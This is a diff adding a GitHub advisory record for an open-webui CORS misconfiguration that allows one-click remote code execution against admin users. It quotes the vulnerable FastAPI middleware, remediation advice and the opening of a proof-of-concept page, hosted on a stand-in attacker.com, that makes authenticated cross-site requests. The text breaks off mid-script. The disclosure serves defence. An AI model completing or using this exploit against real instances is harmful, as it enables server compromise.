@@ -1,0 +1,54 @@
+{
+ "affected": [],
+ "aliases": [],
+ "cvss": [
+  {
+   "assigner": "GitHub (GHSA)",
+   "baseScore": 8.3,
+   "severity": null,
+   "type": "Secondary",
+   "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:H/I:H/A:H",
+   "version": "3.1"
+  }
+ ],
+ "cwe": [
+  "CWE-613"
+ ],
+ "description_official": "# GitHub Security Lab (GHSL) Vulnerability Report, open-webui: `GHSL-2024-174`, `GHSL-2024-175`\n\nThe [GitHub Security Lab](https://securitylab.github.com) team has identified potential security vulnerabilities in [open-webui](https://github.com/open-webui/open-webui).\n\nWe are committed to working with you to help resolve these issues. In this report you will find everything you need to effectively coordinate a resolution of these issues with the GHSL team.\n\nIf at any point you have concerns or questions about this process, please do not hesitate to reach out to us at `securitylab@github.com` (please include `GHSL-2024-174` or `GHSL-2024-175` as a reference). See also [this blog post](https://github.blog/2022-04-22-removing-the-stigma-of-a-cve/) written by GitHub's Advisory Curation team which explains what CVEs and advisories are, why they are important to track vulnerabilities and keep downstream users informed, the CVE assigning process, and how they are used to keep open source software secure.\n\nIf you are _NOT_ the correct point of contact for this report, please let us know!\n\n## Summary\n\nDue to a CORS misconfiguration and session validation issue, an attacker may be able to perform a 1 click attack against browsers with admin access to openwebui, resulting in remote code execution in the openwebui instance. The openwebui application runs as root in Docker container's default setup, which allows for complete compromise of the container.\n\n## Project\n\nopen-webui\n\n## Tested Version\n\n[v0.3.10](https://github.com/open-webui/open-webui/releases/tag/v0.3.10)\n\n## Details\n\n### Issue 1: CORS misconfiguration on multiple routers (`GHSL-2024-174`)\n\nCORS misconfigurations exist on multiple routers of open-webui which results in allowing arbitrary websites to make authenticated cross site requests to openwebui. Accounts with access to the `/api/v1/functions` endpoint (admins) can execute arbitrary code on the openwebui instance. \n\nThe following pattern occurs at the following routers:\n1. [backend/apps/webui/main.py](https://github.com/open-webui/open-webui/blob/v0.3.10/backend/apps/webui/main.py#L92)\n2. [backend/apps/audio/main.py](https://github.com/open-webui/open-webui/blob/v0.3.10/backend/apps/audio/main.py#L58)\n3. [backend/apps/images/main.py](https://github.com/open-webui/open-webui/blob/v0.3.10/backend/apps/images/main.py#L60)\n4. [backend/apps/rag/main.py](https://github.com/open-webui/open-webui/blob/v0.3.10/backend/apps/rag/main.py#L246)\n5. [backend/apps/openai/main.py](https://github.com/open-webui/open-webui/blob/v0.3.10/backend/apps/openai/main.py#L47)\n6. [backend/apps/ollama/main.py](https://github.com/open-webui/open-webui/blob/v0.3.10/backend/apps/ollama/main.py#L62)\n7. [backend/main.py](https://github.com/open-webui/open-webui/blob/v0.3.10/backend/main.py#L881)\n```python\napp.add_middleware(\n    CORSMiddleware,\n    allow_origins=[\"*\"],\n    allow_credentials=True,\n    allow_methods=[\"*\"],\n    allow_headers=[\"*\"],\n)\n```\n\n#### Impact\n\nThis issue may lead to `Remote Code Execution`.\n\n#### Remediation\n\nThe FastAPI CORS middleware is not safe by default, meaning it reflects the origin when specifying `allow_origins=[\"*\"]`.  Remove the vulnerable, broad origin and allow users to dynamically setup the exact allowed origins via the administration panel or config file, do not allow for broad origins such as `\"*\"` or `\"*.com\"`\n\n#### Proof of Concept\n\nHost the following code on your website, `attacker.com`. Open the webpage using Firefox, and click on the webpage as instructed. Check your openwebui host to see the result of the command `whoami` placed into a newly created file `/tmp/whoami.txt`. Ensure you have logged into an admin open-webui account \n```javascript\n<body>\n    <p>Click here to login.</p>\n    <div id=\"response\"></div>\n \n    <script>\n      //Firefox cross site cookie request bypass\n      const url = 'http://localhost:3000/static/favicon.png';\n      document.addEventListener(\"DOMContentLoaded\", () => {\n        document.o",
+ "exploitation": {
+  "publicExploit": false
+ },
+ "ghsa_severity": "HIGH",
+ "id": "GHSA-6xcp-7mpr-m7wm",
+ "lastModified": "2026-12-22T23:12:50Z",
+ "packages": [
+  {
+   "ecosystem": "pip",
+   "name": "open-webui",
+   "patched": "0.3.33",
+   "vulnerable": "< 0.3.33"
+  }
+ ],
+ "published": "2026-05-11T14:02:04Z",
+ "references": [
+  {
+   "kind": "analysis",
+   "tags": [],
+   "url": "https://github.com/open-webui/open-webui/security/advisories/GHSA-6xcp-7mpr-m7wm"
+  },
+  {
+   "kind": "analysis",
+   "tags": [],
+   "url": "https://github.com/advisories/GHSA-6xcp-7mpr-m7wm"
+  }
+ ],
+ "sources": [
+  {
+   "kind": "official",
+   "license": "CC-BY-4.0",
+   "name": "GitHub Advisory Database",
+   "url": "https://github.com/advisories/GHSA-6xcp-7mpr-m7wm"
+  }
+ ],
+ "title": "Open WebUI has a CORS misconfiguration and session validation issue"
+}
